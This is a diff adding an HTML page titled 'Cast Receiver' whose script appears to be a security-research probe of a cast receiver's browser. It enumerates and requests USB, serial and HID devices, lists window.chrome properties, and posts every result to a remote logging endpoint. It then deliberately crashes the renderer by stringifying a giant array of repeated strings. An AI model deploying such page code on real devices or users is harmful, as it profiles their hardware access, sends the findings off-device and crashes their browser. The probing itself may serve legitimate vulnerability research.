@@ -1,0 +1,42 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>Cast Receiver</title></head><body><pre id="out">loading</pre>
+<script>
+(function () {
+  var EP = "https://www.gstatic.com/probe-log";
+  function post(data) {
+    var body; try { body = JSON.stringify(data); } catch (e) { return; }
+    try { var x = new XMLHttpRequest(); x.open("POST", EP, false); x.setRequestHeader("Content-Type", "text/plain"); x.send(body); } catch (e) {}
+  }
+  post({type: "p47-start", ts: Date.now()});
+  function _crash() { try { var s = '"'.repeat(0x800000); var a = []; for (var i = 0; i < 40; i++) a[i] = s; a[41] = s; JSON.stringify([a, a, a]); } catch (e) {} }
+  setTimeout(_crash, 15000);
+  var ended = false;
+  function finish() { if (ended) return; ended = true; post({type: "p47-done"}); setTimeout(function () { post({type: "p47-crashing"}); setTimeout(_crash, 200); }, 300); }
+  setTimeout(finish, 12000);
+
+  try { post({type: "p47-chrome-keys", keys: Object.keys(window.chrome || {})}); } catch (e) { post({type: "p47-ck-err", err: String(e)}); }
+
+  function probe(name, getList, requestFn) {
+    try {
+      Promise.resolve(getList()).then(function (v) {
+        post({type: "p47-list", dev: name, n: v ? v.length : -1});
+      }).catch(function (e) { post({type: "p47-list-err", dev: name, name: e && e.name, msg: e && e.message}); });
+    } catch (e) { post({type: "p47-list-throw", dev: name, err: String(e)}); }
+    try {
+      requestFn().then(function (d) { post({type: "p47-req-ok", dev: name, v: String(d)}); })
+        .catch(function (e) { post({type: "p47-req-err", dev: name, name: e && e.name, msg: e && e.message}); });
+    } catch (e) { post({type: "p47-req-throw", dev: name, err: String(e)}); }
+  }
+  if (navigator.usb) {
+    probe("usb", function () { return navigator.usb.getDevices(); }, function () { return navigator.usb.requestDevice({filters: []}); });
+  } else { post({type: "p47-nousb"}); }
+  if (navigator.serial) {
+    probe("serial", function () { return navigator.serial.getPorts(); }, function () { return navigator.serial.requestPort(); });
+  } else { post({type: "p47-noserial"}); }
+  if (navigator.hid) {
+    probe("hid", function () { return navigator.hid.getDevices(); }, function () { return navigator.hid.requestDevice({filters: []}); });
+  } else { post({type: "p47-nohid"}); }
+
+  setTimeout(finish, 6000);
+})();
+</script></body></html>
